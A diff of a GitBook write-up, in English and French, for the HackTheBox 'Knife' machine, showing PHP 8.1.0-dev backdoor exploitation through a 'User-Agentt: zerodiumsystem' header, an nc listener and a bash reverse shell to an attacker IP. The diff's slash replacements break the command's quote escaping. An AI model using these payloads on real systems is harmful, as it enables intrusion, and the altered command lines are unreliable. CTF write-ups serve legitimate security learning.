@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Knife HackTheBox Easy Linux machine writeup covering PHP 8.1.0-dev -
   'User-Agent' remote code execution [RCE] and abusing Sudoers Privilege (Knife
@@ -31,8 +31,8 @@ layout:
 {% hint style="warning" %}
 Skills:
 
-* PHP 8.1.0-dev - 'User-Agent' Remote Code Execution \[RCE]
-* Abusing Sudoers Privilege (Knife Binary) \[Privilege Escalation]
+* PHP 8.1.0-dev - 'User-Agent' Remote Code Execution /[RCE]
+* Abusing Sudoers Privilege (Knife Binary) /[Privilege Escalation]
 {% endhint %}
 
 ## Recognition
@@ -96,7 +96,7 @@ on trouve une vulnerabilite associe au user-agent de php de cette version
 
 A vulnerability in `User-Agent` allows remote code execution.
 
-1. **Simple command execution**\
+1. **Simple command execution**/
    Send an HTTP request with a modified `User-Agent`:
 
 ```bash
@@ -107,7 +107,7 @@ Result: The user group `james` appears in the response.
 
 <figure><img src="../../../.gitbook/assets/image (969).png" alt=""><figcaption></figcaption></figure>
 
-2. **Obtention d'un reverse shell**\
+2. **Obtention d'un reverse shell**/
    Configure a listener on your machine:
 
 ```bash
@@ -117,12 +117,12 @@ nc -nvlp 443
 Then send the command to execute a reverse shell:
 
 ```bash
-curl -s -X GET http://10.10.10.242 -H "User-Agentt: zerodiumsystem('bash -c \"bash -i >& /dev/tcp/10.10.14.26/443 0>&1\"');"
+curl -s -X GET http://10.10.10.242 -H "User-Agentt: zerodiumsystem('bash -c /"bash -i >& /dev/tcp/10.10.14.26/443 0>&1/"');"
 ```
 
 <figure><img src="../../../.gitbook/assets/image (970).png" alt=""><figcaption></figcaption></figure>
 
-3. **Improved shell experience**\
+3. **Improved shell experience**/
    Rendre le terminal plus interactif :
 
 ```bash
